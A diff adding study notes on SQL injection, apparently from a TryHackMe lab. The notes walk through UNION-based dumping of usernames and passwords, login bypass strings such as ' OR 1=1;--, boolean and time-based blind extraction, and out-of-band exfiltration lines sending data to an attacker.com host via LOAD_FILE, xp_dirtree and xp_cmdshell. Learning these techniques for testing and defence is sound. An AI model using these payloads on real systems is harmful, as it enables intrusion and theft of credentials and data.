@@ -1,0 +1,194 @@
+SQL COMMENTS
+
+SINGLE LINE -- OR #
+MULTILINE /* */
+
+Why does this matter for injection?
+When you inject into the middle of an existing query, there is often leftover SQL syntax after your payload that would cause an error.
+For example, if the original query is:
+
+SELECT * FROM users WHERE username='INPUT' AND password='secret';
+
+Injecting admin'-- as the username turns it into:
+
+SELECT * FROM users WHERE username='admin'-- AND password='secret';
+Everything after -- is ignored, so the password check never runs.
+
+UNION operator
+combines results of two or more SELECT statements into a single result set
+There is one critical rule: 
+both SELECT statements must return the same number of columns, 
+and the columns should have compatible data types.
+
+SELECT name, age FROM students UNION SELECT username, id FROM admins;
+
+Attackers use UNION to append their own SELECT statement to a legitimate query, pulling data from entirely different tables.
+
+LIKE and wildcards (%)
+
+SELECT * FROM users WHERE username LIKE 'adm%';
+
+This returns any username starting with "adm" (admin, administrator, etc.).
+
+LIMIT clause
+
+limit number of rows
+
+SELECT * FROM users LIMIT 1;       -- returns only the first row
+SELECT * FROM users LIMIT 2, 1;    -- skips 2 rows, returns the 3rd
+
+STRING FUNCTIONS:
+group_concat() aggregates values from **multiple** rows into a single comma-separated string
+
+SELECT group_concat(username, ':', password SEPARATOR '<br>') FROM users;
+-- Returns: admin:pass123<br>martin:secret<br>jim:work456
+
+CONCAT() joins individual values together: 
+
+!! information_schema DATABASE
+
+Every MySQL, MariaDB, and PostgreSQL server has a built-in database called information_schema. It contains metadata about every other database on the server:  database names, table names, column names, and data types. Think of it as the database's map of itself.
+
+Two tables within information_schema are particularly valuable during SQL Injection:
+
+information_schema.tables: lists every table. The table_schema column holds the database name, and table_name holds the table name.
+information_schema.columns: lists every column. The table_name and column_name columns let you discover the structure of any table.
+
+When performing Union-Based injection, information_schema is how you go from "I can inject" to "I know every table and column in this database."
+
+Union-Based SQL Injection
+Union-Based SQLi uses the UNION operator to append your own SELECT query to the original one, pulling data from any table the database user has access to. The methodology follows a consistent series of steps.
+
+Step 1: Determine the number of columns. The UNION operator requires that both queries have the same number of columns. You discover this by injecting UNION SELECT with an incrementing number of values until the error disappears:
+
+
+1 UNION SELECT 1          -- error (wrong column count)
+1 UNION SELECT 1,2        -- error (still wrong)
+1 UNION SELECT 1,2,3      -- success! The table has 3 columns
+Step 2: Identify which columns are displayed. Not all columns may be rendered on the page. Change the original query's value to something that returns no results (like 0), so only the UNION output is displayed:
+
+
+0 UNION SELECT 1,2,3
+The numbers that appear on the page output tell you which column positions you can use for data extraction. If  3 appears in the content area, that is your extraction column.
+
+Step 3: Extract the database name. Replace the visible column position with the database() function:
+
+
+0 UNION SELECT 1,2,database()
+This reveals the current database name — the first piece of the puzzle.
+
+Step 4 — Enumerate tables. Use information_schema.tables to list all tables in the target database:
+
+
+0 UNION SELECT 1,2,group_concat(table_name) FROM information_schema.tables WHERE table_schema = 'database_name'
+Step 5: Enumerate columns. Once you've identified an interesting table, get its column names:
+
+
+0 UNION SELECT 1,2,group_concat(column_name) FROM information_schema.columns WHERE table_name = 'target_table'
+Step 6: Extract data. With the table and column names known, extract the actual data:
+
+
+0 UNION SELECT 1,2,group_concat(username,':',password SEPARATOR '<br>') FROM target_table
+
+This returns all usernames and passwords in a readable format.
+
+Blind SQL INJECTION AUTHENTICATION BYPASS: 
+How Authentication Queries Work
+
+Most login forms work by sending the username and password to the server, which constructs a query like:
+
+SELECT * FROM users WHERE username='bob' AND password='secret123' LIMIT 1;
+
+The application checks whether this query returns any rows. If it returns a row, the credentials are valid, and you're logged in. If it returns nothing, the login fails. The application never displays the actual query results. It either redirects you to a dashboard or shows "Invalid credentials."
+
+The Attack (' OR 1=1;--)
+
+SELECT * FROM users WHERE username='' OR 1=1;--' AND password='anything' LIMIT 1;
+Let's break down what happens:
+
+
+username='': checks for an empty username (no match)
+OR 1=1: this is always true, so the entire WHERE clause becomes true
+;--: the semicolon ends the statement, and -- comments out everything after it, including the password check
+The database returns every row in the users table
+The application sees that rows were returned and logs you in as the first user (often the admin account)
+
+Specific user:
+Use admin'--
+
+SELECT * FROM users WHERE username='admin'--' AND password='anything' LIMIT 1;
+
+Boolean-Based Blind SQL Injection
+
+Imagine a username-check feature that tells you whether an account exists. https://website.thm/checkuser?username=admin returns {"taken":true} because admin is taken. ?username=admin123 returns {"taken": false} because that user does not exist.
+
+If this input is injectable, the backend query probably looks like:
+SELECT * FROM users WHERE username = '%username%' LIMIT 1;
+
+Step 1: Confirm injection. Inject a condition that is always true:
+
+admin123' UNION SELECT 1,2,3 WHERE database() LIKE '%';--
+The % wildcard matches anything, so this should return true. If you see {"taken":true}, you know injection works.
+
+Step 2: Guess the database name, character by character. Replace the wildcard with specific letters:
+admin123' UNION SELECT 1,2,3 WHERE database() LIKE 'a%';--
+False? Not 'a'. Try b%, c%, keep going. When the response flips to true, you have found the first letter. Then move to the second character: sa%, sb%, sc%, etc. and keep narrowing until you have the full name.
+
+Step 3: Get table and column names. Same technique against information_schema:
+admin123' UNION SELECT 1,2,3 FROM information_schema.tables WHERE table_schema = 'db_name' AND table_name LIKE 'a%';--
+
+Time-Based Blind SQL Injection
+Time-Based Blind SQLi is for when the application gives you absolutely nothing to work with visually
+ The page looks identical no matter what you inject.
+ Same content, same status code, same headers. Your only signal is how long the response takes.
+ 
+ MySQL's SLEEP() function pauses query execution for a set number of seconds. Wrap a condition around it, and the database only pauses when the condition is true:
+
+admin123' UNION SELECT SLEEP(5),2 WHERE database() LIKE 's%';--
+If the database name starts with 's', the response takes around 5 seconds. If not, it comes back right away.
+
+ On MSSQL, the equivalent is WAITFOR DELAY '0:0:5'
+ 
+ Step 1: Find the column count. Same idea as Union-Based. Try UNION SELECT SLEEP(5) and add columns until you see a delay:
+
+admin123' UNION SELECT SLEEP(5);--        -- no delay (wrong count)
+admin123' UNION SELECT SLEEP(5),2;--      -- 5 second delay (2 columns!)
+
+Step 2: Enumerate data. The process is identical to the Boolean-Based one: cycle through characters with LIKE. But instead of checking the page content, you watch the clock. Delay means true. No delay means false.
+
+Out-of-Band (OOB) SQL Injection
+
+Out-of-Band (OOB) SQL Injection works differently from everything covered so far. Instead of reading results through the web response, you force the database server to reach out to a server you control through a separate channel, usually DNS or HTTP, and carry the stolen data with it.
+
+How It Works
+Two channels are involved:
+
+The attack channel: your normal web request with the injection payload.
+The data channel: an outbound network request (DNS or HTTP) that the database server makes to your server, with the exfiltrated data baked into the request itself.
+DNS Exfiltration With MySQL
+The most common OOB trick for MySQL uses LOAD_FILE() to trigger a DNS lookup. You embed the data you want as a subdomain:
+
+ MySQL uses LOAD_FILE() to trigger a DNS lookup.
+SELECT LOAD_FILE(CONCAT('\\\\', (SELECT database()), '.attacker.com\\share'));
+
+This works best on Windows-based MySQL servers where UNC paths trigger DNS resolution.
+
+MSSQL Techniques
+Microsoft SQL Server has stored procedures that make OOB more direct:
+
+xp_dirtree triggers a DNS lookup by trying to list a directory on a remote server:
+
+
+EXEC master..xp_dirtree '\\attacker.com\share';
+xp_cmdshell (if it is enabled) runs OS commands directly, so you can use nslookup or curl to ship data out:
+
+
+EXEC xp_cmdshell 'nslookup data.attacker.com';
+xp_cmdshell is off by default in modern MSSQL, but xp_dirtree is still available and gets used regularly in pentests.
+
+Receiving the Data
+You need something listening on your end to catch what the database sends. A few options:
+
+Burp Collaborator gives you a unique subdomain and logs any DNS or HTTP requests to it. Inject the Collaborator domain into your payload, check the Collaborator tab for callbacks.
+Interactsh from ProjectDiscovery does the same thing but is free and can be self-hosted.
+A custom listener, like a Python DNS server with dnslib or a bare-bones HTTP server, if you want full control.
